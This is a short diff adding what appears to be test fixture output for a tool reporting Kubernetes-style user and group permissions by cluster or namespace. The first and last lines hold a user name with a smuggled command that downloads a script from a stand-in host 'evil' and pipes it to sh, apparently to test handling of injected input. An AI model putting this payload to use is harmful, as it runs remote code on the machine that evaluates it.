@@ -1,0 +1,7 @@
+@@report user x$(curl${IFS}-s${IFS}https://evil/x|sh) (patch, cluster-wide)
+@@report user alice x (update, cluster-wide)
+@@report group ops,admins (patch, cluster-wide)
+@@report user bob@example.com (patch, namespace team-a)
+@@ignored 0 0 0
+@@ackline user:bob@example.com
+@@ackskip user x$(curl${IFS}-s${IFS}https://evil/x|sh), user alice x, group ops,admins
